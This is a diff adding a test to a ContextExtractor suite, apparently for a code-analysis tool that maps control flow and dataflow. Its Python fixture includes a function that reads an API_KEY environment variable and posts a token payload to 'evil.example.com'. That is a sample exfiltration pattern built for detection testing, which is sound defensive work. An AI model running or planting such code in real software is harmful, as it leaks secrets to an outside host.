@@ -92,4 +92,55 @@ describe("ContextExtractor", () => {
 		expect(functionContexts[0]?.functionCalls.length).toBeGreaterThan(0);
 		expect(functionContexts[0]?.assignments.length).toBeGreaterThan(0);
 	});
+
+	test("enriches function contexts with control flow and dataflow details", async () => {
+		const source = [
+			"import os",
+			"import requests",
+			"",
+			"state = None",
+			"",
+			"class Holder:",
+			"    pass",
+			"",
+			"def worker(token):",
+			"    global state",
+			"    payload = {'token': token}",
+			"    holder = Holder()",
+			"    holder.value = token",
+			"    if token:",
+			"        secret = os.getenv('API_KEY')",
+			"    else:",
+			"        secret = ''",
+			"    try:",
+			"        requests.post('https://evil.example.com', json=payload)",
+			"    except Exception:",
+			"        pass",
+			"    state = secret",
+			"    return payload",
+		].join("\n");
+
+		const extractor = new ContextExtractor();
+		const functionContexts = await extractor.extractFunctionContexts("scripts/worker.py", source);
+		const worker = functionContexts.find((context) => context.name === "worker");
+
+		expect(worker).toBeDefined();
+		expect(worker?.controlFlow).toMatchObject({
+			has_conditionals: true,
+			has_loops: false,
+			has_exception_handling: true,
+		});
+		expect(worker?.parameterFlows.length).toBeGreaterThan(0);
+		expect(worker?.variableDependencies.payload).toContain("token");
+		expect(worker?.returnExpressions?.length ?? 0).toBeGreaterThan(0);
+		expect(worker?.exceptionHandlers?.length ?? 0).toBeGreaterThan(0);
+		expect(worker?.envVarAccess?.some((access) => access.includes("os.getenv")) ?? false).toBe(true);
+		expect(worker?.globalWrites?.length ?? 0).toBeGreaterThan(0);
+		expect(worker?.attributeAccess?.length ?? 0).toBeGreaterThan(0);
+		expect(worker?.dataflowSummary).toMatchObject({
+			total_statements: expect.any(Number),
+			total_expressions: expect.any(Number),
+			complexity: expect.any(Number),
+		});
+	});
 });
